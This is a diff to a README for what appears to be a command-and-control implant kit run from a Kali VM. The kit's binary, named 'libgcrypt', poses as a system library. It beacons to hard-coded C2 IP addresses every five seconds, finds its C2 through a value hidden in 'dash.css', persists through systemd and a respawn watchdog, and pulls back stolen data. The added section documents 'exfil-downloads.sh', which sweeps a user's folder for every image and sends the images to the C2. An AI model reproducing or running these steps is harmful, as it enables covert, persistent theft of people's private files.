@@ -14,7 +14,7 @@
 ```bash
 git clone https://github.com/jestermoon01/podamn.git
 cd podamn
-chmod +x libgcrypt run-in-kali.sh pull-exfil.sh
+chmod +x libgcrypt run-in-kali.sh pull-exfil.sh exfil-downloads.sh
 ./run-in-kali.sh resolve      # -> 92.119.165.74 fresh
 ./run-in-kali.sh              # full loop: local dead drop + beacon every 5s
 ./run-in-kali.sh rotate glass # one word -> C2 92.119.165.201 (binary unchanged)
@@ -47,6 +47,23 @@ out of the VM:
 ./pull-exfil.sh serve    # serve ./received/ over HTTP to download from the host
 ```
 
+## Grab every image in a folder and exfiltrate it
+
+`exfil-downloads.sh` walks a folder (default `~/Downloads`), collects every image
+it finds, and ships them to the C2 in one archive.
+
+```bash
+./exfil-downloads.sh                 # every image under ~/Downloads
+./exfil-downloads.sh /root/Pictures  # any folder
+HOST=192.168.1.6 ./exfil-downloads.sh   # force the C2 host ip (bridged lab)
+```
+
+It resolves the C2 from `dash.css`, drops any stale `lo` alias, points the C2 at
+the host (auto-detects VirtualBox NAT → `10.0.2.2`, override with `HOST=<ip>`),
+stages the images in a temp dir, then runs `./libgcrypt --exfil`. The archive
+lands in the C2's `received/exfil-<ts>.tgz` (host) or the package folder
+(in-VM) — pull it with `./pull-exfil.sh` or the C2's `:8080` page.
+
 ## Point it at a C2 on your Windows host (bridged VM)
 
 Run `c2-host\c2_host.py` on the host and give the host the resolved C2 address
@@ -73,6 +90,7 @@ browsable at `http://192.168.1.6:8080/`).
 | `watchdog.sh` | Respawn loop used by `bg` (relaunches the implant 2 s after it dies). |
 | `persist.sh` | Install/uninstall a systemd unit (`Restart=always`, survives reboot). |
 | `pull-exfil.sh` | Pull what the C2 exfiltrated out of Kali (unpack the newest `exfil-*.tgz`, or serve `received/` over HTTP). |
+| `exfil-downloads.sh` | Find every image in a folder (default `~/Downloads`) and exfiltrate them to the C2 as one archive. |
 | `build-libgcrypt.sh` | Rebuild the ELF natively in Kali. |
 | `README-KALI.md` | Full package instructions. |
 
